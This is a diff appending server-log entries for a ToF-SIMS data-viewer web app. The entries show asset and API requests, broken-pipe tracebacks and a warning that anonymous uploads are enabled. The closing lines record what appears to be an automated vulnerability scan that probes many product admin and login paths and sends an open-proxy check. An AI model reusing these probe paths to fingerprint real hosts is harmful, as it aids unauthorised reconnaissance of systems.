@@ -14768,3 +14768,1529 @@ Traceback (most recent call last):
     self._sock.sendall(b)
 BrokenPipeError: [Errno 32] Broken pipe
 
+2026-12-11 16:19:43,922 INFO serving /mnt/ceph_drive/processed on http://0.0.0.0:8765/  (log: /home/cloud/tof_sims_driver/sims_server.log)
+2026-12-11 16:19:43,922 INFO uploads enabled -> /mnt/ceph_drive/processed_uploads (anyone who can reach this port can upload; use --no-upload to disable)
+2026-12-11 16:19:44,147 INFO 10.53.8.140 - "GET / HTTP/1.1" 200 -
+2026-12-11 16:19:44,344 INFO 10.53.8.140 - "GET /flutter_bootstrap.js HTTP/1.1" 200 -
+2026-12-11 16:19:44,491 INFO 10.53.8.140 - "GET /manifest.json HTTP/1.1" 200 -
+2026-12-11 16:19:44,636 INFO 10.53.8.140 - "GET /main.dart.js HTTP/1.1" 200 -
+2026-12-11 16:19:46,513 INFO 10.53.8.140 - "GET /assets/FontManifest.json HTTP/1.1" 200 -
+2026-12-11 16:19:46,533 INFO 10.53.8.140 - "GET /favicon.png HTTP/1.1" 200 -
+2026-12-11 16:19:46,901 INFO 10.53.8.140 - "GET /assets/fonts/MaterialIcons-Regular.otf HTTP/1.1" 200 -
+2026-12-11 16:19:46,902 INFO 10.53.8.140 - "GET /assets/packages/cupertino_icons/assets/CupertinoIcons.ttf HTTP/1.1" 200 -
+2026-12-11 16:20:34,944 INFO 10.53.8.140 - "GET /app.html HTTP/1.1" 200 -
+2026-12-11 16:20:35,150 INFO 10.53.8.140 - "GET / HTTP/1.1" 200 -
+2026-12-11 16:20:35,210 INFO 10.53.8.140 - "GET /plotly.js HTTP/1.1" 200 -
+2026-12-11 16:20:35,334 ERROR 500 GET /plotly.js:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 170, in do_GET
+    return self._send(200, plotly_js(), "application/javascript")
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 144, in _send
+    self.wfile.write(body)
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+2026-12-11 16:20:35,334 INFO 10.53.8.140 - "GET /plotly.js HTTP/1.1" 500 -
+2026-12-11 16:20:35,335 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 170, in do_GET
+    return self._send(200, plotly_js(), "application/javascript")
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 144, in _send
+    self.wfile.write(body)
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+During handling of the above exception, another exception occurred:
+
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 424, in handle_one_request
+    method()
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 233, in do_GET
+    self._json({"error": f"{type(e).__name__}: {e}"}, 500)
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 143, in _send
+    self.end_headers()
+  File "/usr/lib/python3.12/http/server.py", line 538, in end_headers
+    self.flush_headers()
+  File "/usr/lib/python3.12/http/server.py", line 542, in flush_headers
+    self.wfile.write(b"".join(self._headers_buffer))
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+2026-12-11 16:20:35,430 INFO 10.53.8.140 - "GET /flutter_bootstrap.js HTTP/1.1" 200 -
+2026-12-11 16:20:35,453 INFO 10.53.8.140 - "GET /manifest.json HTTP/1.1" 200 -
+2026-12-11 16:20:35,811 INFO 10.53.8.140 - "GET /main.dart.js HTTP/1.1" 200 -
+2026-12-11 16:20:38,326 INFO 10.53.8.140 - "GET /assets/FontManifest.json HTTP/1.1" 200 -
+2026-12-11 16:20:38,611 INFO 10.53.8.140 - "GET /assets/fonts/MaterialIcons-Regular.otf HTTP/1.1" 200 -
+2026-12-11 16:20:38,613 INFO 10.53.8.140 - "GET /assets/packages/cupertino_icons/assets/CupertinoIcons.ttf HTTP/1.1" 200 -
+2026-12-11 16:20:38,898 INFO 10.53.8.140 - "GET /app.html HTTP/1.1" 200 -
+2026-12-11 16:20:39,156 INFO 10.53.8.140 - "GET /plotly.js HTTP/1.1" 200 -
+2026-12-11 16:20:45,311 INFO 10.53.8.140 - "GET /api/config HTTP/1.1" 200 -
+2026-12-11 16:20:45,315 INFO 10.53.8.140 - "GET /api/upload/status HTTP/1.1" 200 -
+2026-12-11 16:20:45,359 INFO 10.53.8.140 - "GET /api/samples HTTP/1.1" 200 -
+2026-12-11 16:20:45,834 INFO 10.53.8.140 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-11 16:20:46,905 INFO 10.53.8.140 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-11 16:20:49,546 INFO 10.53.8.140 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-11 16:20:51,127 INFO 10.53.8.140 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-13 21:02:11,817 INFO serving /mnt/ceph_drive/processed on http://0.0.0.0:8765/  (log: /home/cloud/tof_sims_driver/sims_server.log)
+2026-12-13 21:02:11,818 INFO uploads enabled -> /mnt/ceph_drive/processed_uploads (anyone who can reach this port can upload; use --no-upload to disable)
+2026-12-13 21:02:54,116 INFO 10.53.24.85 - "GET / HTTP/1.1" 200 -
+2026-12-13 21:02:54,390 INFO 10.53.24.85 - "GET /flutter_bootstrap.js HTTP/1.1" 200 -
+2026-12-13 21:02:54,772 INFO 10.53.24.85 - "GET /main.dart.js HTTP/1.1" 200 -
+2026-12-13 21:02:56,313 INFO 10.53.24.85 - "GET /manifest.json HTTP/1.1" 200 -
+2026-12-13 21:02:56,393 INFO 10.53.24.85 - "GET /assets/FontManifest.json HTTP/1.1" 200 -
+2026-12-13 21:02:56,694 INFO 10.53.24.85 - "GET /assets/fonts/MaterialIcons-Regular.otf HTTP/1.1" 200 -
+2026-12-13 21:02:56,694 INFO 10.53.24.85 - "GET /assets/packages/cupertino_icons/assets/CupertinoIcons.ttf HTTP/1.1" 200 -
+2026-12-13 21:02:57,054 INFO 10.53.24.85 - "GET /app.html HTTP/1.1" 200 -
+2026-12-13 21:02:57,411 INFO 10.53.24.85 - "GET /plotly.js HTTP/1.1" 200 -
+2026-12-13 21:03:01,023 INFO 10.53.24.85 - "GET /api/upload/status HTTP/1.1" 200 -
+2026-12-13 21:03:01,037 INFO 10.53.24.85 - "GET /api/config HTTP/1.1" 200 -
+2026-12-13 21:03:01,072 INFO 10.53.24.85 - "GET /api/samples HTTP/1.1" 200 -
+2026-12-13 21:03:01,636 INFO 10.53.24.85 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-13 21:03:02,912 INFO 10.53.24.85 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-13 21:03:05,377 INFO 10.53.24.85 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-13 21:03:07,071 INFO 10.53.24.85 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-13 21:06:54,717 INFO 10.53.24.85 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-13 21:14:25,946 INFO 10.53.24.85 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-13 21:16:26,071 INFO 10.53.24.85 - "POST /api/export HTTP/1.1" 200 -
+2026-12-14 10:04:48,513 INFO serving /mnt/ceph_drive/processed on http://0.0.0.0:8765/  (log: /home/cloud/tof_sims_driver/sims_server.log)
+2026-12-14 10:04:48,514 INFO uploads enabled -> /mnt/ceph_drive/processed_uploads (anyone who can reach this port can upload; use --no-upload to disable)
+2026-12-14 10:05:27,552 INFO 10.53.16.108 - "GET / HTTP/1.1" 200 -
+2026-12-14 10:05:27,726 INFO 10.53.16.108 - "GET /flutter_bootstrap.js HTTP/1.1" 200 -
+2026-12-14 10:05:27,848 INFO 10.53.16.108 - "GET /manifest.json HTTP/1.1" 200 -
+2026-12-14 10:05:28,107 INFO 10.53.16.108 - "GET /main.dart.js HTTP/1.1" 200 -
+2026-12-14 10:05:29,891 INFO 10.53.16.108 - "GET /assets/FontManifest.json HTTP/1.1" 200 -
+2026-12-14 10:05:29,891 INFO 10.53.16.108 - "GET /favicon.png HTTP/1.1" 200 -
+2026-12-14 10:05:30,127 INFO 10.53.16.108 - "GET /assets/fonts/MaterialIcons-Regular.otf HTTP/1.1" 200 -
+2026-12-14 10:05:30,129 INFO 10.53.16.108 - "GET /assets/packages/cupertino_icons/assets/CupertinoIcons.ttf HTTP/1.1" 200 -
+2026-12-14 10:05:30,548 INFO 10.53.16.108 - "GET /app.html HTTP/1.1" 200 -
+2026-12-14 10:05:30,850 INFO 10.53.16.108 - "GET /plotly.js HTTP/1.1" 200 -
+2026-12-14 10:05:34,735 INFO 10.53.16.108 - "GET /api/config HTTP/1.1" 200 -
+2026-12-14 10:05:34,736 INFO 10.53.16.108 - "GET /api/upload/status HTTP/1.1" 200 -
+2026-12-14 10:05:34,777 INFO 10.53.16.108 - "GET /api/samples HTTP/1.1" 200 -
+2026-12-14 10:05:35,377 INFO 10.53.16.108 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-14 10:05:36,445 INFO 10.53.16.108 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-14 10:05:38,883 INFO 10.53.16.108 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-14 10:05:40,212 INFO 10.53.16.108 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-14 10:05:56,987 INFO 10.53.16.108 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-14 10:05:57,220 INFO 10.53.16.108 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-14 10:05:57,791 INFO 10.53.16.108 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-14 10:05:57,919 ERROR 500 GET /api/spectrum?sample=6PPD_pos3&bin=0.02:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 213, in do_GET
+    return self._json(store.spectrum(name, box, width, mass_max))
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 144, in _send
+    self.wfile.write(body)
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+2026-12-14 10:05:57,920 INFO 10.53.16.108 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 500 -
+2026-12-14 10:05:57,921 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 213, in do_GET
+    return self._json(store.spectrum(name, box, width, mass_max))
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 144, in _send
+    self.wfile.write(body)
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+During handling of the above exception, another exception occurred:
+
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 424, in handle_one_request
+    method()
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 233, in do_GET
+    self._json({"error": f"{type(e).__name__}: {e}"}, 500)
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 143, in _send
+    self.end_headers()
+  File "/usr/lib/python3.12/http/server.py", line 538, in end_headers
+    self.flush_headers()
+  File "/usr/lib/python3.12/http/server.py", line 542, in flush_headers
+    self.wfile.write(b"".join(self._headers_buffer))
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+2026-12-14 10:05:58,059 INFO 10.53.16.108 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-14 10:05:58,262 INFO 10.53.16.108 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-14 10:05:59,644 INFO 10.53.16.108 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-14 10:05:59,784 INFO 10.53.16.108 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-14 10:06:01,284 INFO 10.53.16.108 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-14 10:14:00,004 INFO 10.53.16.108 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-14 10:16:20,382 INFO 10.53.16.108 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-14 10:20:40,750 INFO 10.53.16.108 - "POST /api/export HTTP/1.1" 200 -
+2026-12-14 12:14:38,198 INFO serving /mnt/ceph_drive/processed on http://0.0.0.0:8765/  (log: /home/cloud/tof_sims_driver/sims_server.log)
+2026-12-14 12:14:38,199 INFO uploads enabled -> /mnt/ceph_drive/processed_uploads (anyone who can reach this port can upload; use --no-upload to disable)
+2026-12-14 12:15:00,499 INFO 10.53.36.207 - "GET / HTTP/1.1" 200 -
+2026-12-14 12:15:00,631 INFO 10.53.36.207 - "GET /flutter_bootstrap.js HTTP/1.1" 200 -
+2026-12-14 12:15:00,737 INFO 10.53.36.207 - "GET /manifest.json HTTP/1.1" 200 -
+2026-12-14 12:15:00,960 INFO 10.53.36.207 - "GET /main.dart.js HTTP/1.1" 200 -
+2026-12-14 12:15:05,570 INFO 10.53.36.207 - "GET /assets/FontManifest.json HTTP/1.1" 200 -
+2026-12-14 12:15:05,581 INFO 10.53.36.207 - "GET /favicon.png HTTP/1.1" 200 -
+2026-12-14 12:15:05,801 INFO 10.53.36.207 - "GET /assets/fonts/MaterialIcons-Regular.otf HTTP/1.1" 200 -
+2026-12-14 12:15:05,802 INFO 10.53.36.207 - "GET /assets/packages/cupertino_icons/assets/CupertinoIcons.ttf HTTP/1.1" 200 -
+2026-12-14 12:15:06,066 INFO 10.53.36.207 - "GET /app.html HTTP/1.1" 200 -
+2026-12-14 12:15:06,335 INFO 10.53.36.207 - "GET /plotly.js HTTP/1.1" 200 -
+2026-12-14 12:15:09,417 INFO 10.53.36.207 - "GET /api/config HTTP/1.1" 200 -
+2026-12-14 12:15:09,420 INFO 10.53.36.207 - "GET /api/upload/status HTTP/1.1" 200 -
+2026-12-14 12:15:09,466 INFO 10.53.36.207 - "GET /api/samples HTTP/1.1" 200 -
+2026-12-14 12:15:10,065 INFO 10.53.36.207 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-14 12:15:11,124 INFO 10.53.36.207 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-14 12:15:13,339 INFO 10.53.36.207 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-14 12:15:15,029 INFO 10.53.36.207 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-14 12:17:25,470 INFO 10.53.36.207 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-14 12:17:25,706 INFO 10.53.36.207 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-14 12:17:26,314 INFO 10.53.36.207 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-14 12:17:26,434 ERROR 500 GET /api/spectrum?sample=6PPD_pos3&bin=0.02:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 213, in do_GET
+    return self._json(store.spectrum(name, box, width, mass_max))
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 144, in _send
+    self.wfile.write(body)
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+2026-12-14 12:17:26,434 INFO 10.53.36.207 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 500 -
+2026-12-14 12:17:26,436 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 213, in do_GET
+    return self._json(store.spectrum(name, box, width, mass_max))
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 144, in _send
+    self.wfile.write(body)
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+During handling of the above exception, another exception occurred:
+
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 424, in handle_one_request
+    method()
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 233, in do_GET
+    self._json({"error": f"{type(e).__name__}: {e}"}, 500)
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 147, in _json
+    self._send(code, json.dumps(obj), "application/json")
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 143, in _send
+    self.end_headers()
+  File "/usr/lib/python3.12/http/server.py", line 538, in end_headers
+    self.flush_headers()
+  File "/usr/lib/python3.12/http/server.py", line 542, in flush_headers
+    self.wfile.write(b"".join(self._headers_buffer))
+  File "/usr/lib/python3.12/socketserver.py", line 840, in write
+    self._sock.sendall(b)
+BrokenPipeError: [Errno 32] Broken pipe
+
+2026-12-14 12:17:26,668 INFO 10.53.36.207 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-14 12:17:26,747 INFO 10.53.36.207 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-14 12:17:28,359 INFO 10.53.36.207 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-14 12:17:28,422 INFO 10.53.36.207 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-14 12:17:29,695 INFO 10.53.36.207 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-14 18:07:12,848 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 404, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+                           ^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-14 18:07:33,146 INFO 10.96.24.24 - "GET / HTTP/1.0" 200 -
+2026-12-14 18:08:18,148 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 404, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+                           ^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-14 18:08:22,337 INFO 10.96.24.24 - code 400, message Bad request version ('Ë')
+2026-12-14 18:08:22,337 INFO 10.96.24.24 - " E»å~cÙ) ûpÅ¾ÅJÛõ+2UÛÐ.É Ë" 400 -
+2026-12-14 18:08:22,339 INFO 10.96.24.24 - code 400, message Bad request version ("-\x9b±\x8c$¼B¶<\x86©\x81\x074øF¾gix=§|ÞX\x91\x14W9âeÈ\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-14 18:08:22,339 INFO 10.96.24.24 - " wC<Ã*öMÍRÊ=-G½ÎG$Ë«æ|³Ð@ -±$¼B¶<©4øF¾gix=§|ÞXW9âeÈ ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:08:23,954 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('t3')
+2026-12-14 18:08:23,955 INFO 10.96.24.24 - "t3 12.2.1" 400 -
+2026-12-14 18:08:24,642 INFO 10.96.24.24 - code 400, message Bad request version ("\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-14 18:08:24,642 INFO 10.96.24.24 - " Ñ#ïËáÑéÖqî¼¢`ñr?ûO ù» °D÷ÁÔ(HÄ¨éï X»Ó{ÅºÜx ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:08:28,844 INFO 10.96.24.24 - code 400, message Bad request version ('ÇGM7\x0f^;©')
+2026-12-14 18:08:28,844 INFO 10.96.24.24 - " B5SS-PÖ-_Äb¬ÍM³	82Ü&=¥g  Ô,k ÇGM7^;©" 400 -
+2026-12-14 18:08:31,247 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 404, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+                           ^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-14 18:08:31,347 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:31,635 INFO 10.96.24.24 - "GET / HTTP/1.0" 200 -
+2026-12-14 18:08:31,745 INFO 10.96.24.24 - "GET /" 200 -
+2026-12-14 18:08:31,845 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:32,054 INFO 10.96.24.24 - "GET /aboutprinter.html HTTP/1.1" 404 -
+2026-12-14 18:08:32,147 INFO 10.96.24.24 - "GET /properties/configuration.php?tab=Status HTTP/1.1" 404 -
+2026-12-14 18:08:32,252 INFO 10.96.24.24 - "GET /properties/description.dhtml HTTP/1.1" 404 -
+2026-12-14 18:08:32,352 INFO 10.96.24.24 - "GET /properties/configuration.php?tab=Status HTTP/1.1" 404 -
+2026-12-14 18:08:32,359 INFO 10.96.24.24 - "GET /header.php?tab=status HTTP/1.1" 404 -
+2026-12-14 18:08:32,644 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:32,852 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:33,043 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:33,152 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:33,353 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:33,547 INFO 10.96.24.24 - "GET /login.php HTTP/1.1" 404 -
+2026-12-14 18:08:33,749 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('GNUTELLA')
+2026-12-14 18:08:33,749 INFO 10.96.24.24 - "GNUTELLA CONNECT/0.6" 400 -
+2026-12-14 18:08:33,849 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('GNUTELLA')
+2026-12-14 18:08:33,849 INFO 10.96.24.24 - "GNUTELLA CONNECT/0.4" 400 -
+2026-12-14 18:08:33,851 INFO 10.96.24.24 - "GET /this_server/all_settings.shtml HTTP/1.1" 404 -
+2026-12-14 18:08:34,041 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:08:34,240 INFO 10.96.24.24 - "GET /Home.do HTTP/1.1" 404 -
+2026-12-14 18:08:34,242 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:34,243 INFO 10.96.24.24 - code 400, message Bad request version ('Secure-HTTP/1.4')
+2026-12-14 18:08:34,243 INFO 10.96.24.24 - "Secure * Secure-HTTP/1.4" 400 -
+2026-12-14 18:08:34,336 INFO 10.96.24.24 - code 400, message Bad request version ('request')
+2026-12-14 18:08:34,336 INFO 10.96.24.24 - "some invalid request" 400 -
+2026-12-14 18:08:34,341 INFO 10.96.24.24 - "GET http://rfi.nessus.org:80/check_proxy.html HTTP/1.0" 404 -
+2026-12-14 18:08:34,441 INFO 10.96.24.24 - "GET /authenticate/login HTTP/1.1" 404 -
+2026-12-14 18:08:34,749 INFO 10.96.24.24 - "GET /start.js HTTP/1.1" 404 -
+2026-12-14 18:08:35,045 INFO 10.96.24.24 - "GET // HTTP/1.1" 200 -
+2026-12-14 18:08:35,056 INFO 10.96.24.24 - "GET /admin_ui/mas/ent/login.html HTTP/1.1" 404 -
+2026-12-14 18:08:35,141 INFO 10.96.24.24 - "GET /tmui/ HTTP/1.1" 404 -
+2026-12-14 18:08:35,440 INFO 10.96.24.24 - "GET /intruvert/jsp/admin/Login.jsp HTTP/1.1" 404 -
+2026-12-14 18:08:35,448 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:08:35,449 INFO 10.96.24.24 - "GET /commoncgi/servlet/CCGIServlet?ApHost=PDT_InterScan_NT&CGIAlias=PDT_InterScan_NT&File=logout.htm HTTP/1.1" 404 -
+2026-12-14 18:08:35,648 INFO 10.96.24.24 - "GET /xmldata?item=All HTTP/1.1" 404 -
+2026-12-14 18:08:35,753 INFO 10.96.24.24 - "GET /netmri/config/userAdmin/login.tdf HTTP/1.1" 404 -
+2026-12-14 18:08:35,936 INFO 10.96.24.24 - "GET /robots.txt HTTP/1.1" 404 -
+2026-12-14 18:08:35,947 INFO 10.96.24.24 - "GET /upnp/BasicDevice.xml HTTP/1.1" 404 -
+2026-12-14 18:08:35,949 INFO 10.96.24.24 - "GET /scgi-bin/platform.cgi HTTP/1.1" 404 -
+2026-12-14 18:08:35,951 INFO 10.96.24.24 - "GET /sitemap.xml HTTP/1.1" 404 -
+2026-12-14 18:08:36,135 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:36,141 INFO 10.96.24.24 - "GET /admin/login.do HTTP/1.1" 404 -
+2026-12-14 18:08:36,236 INFO 10.96.24.24 - "GET /.cobalt HTTP/1.1" 404 -
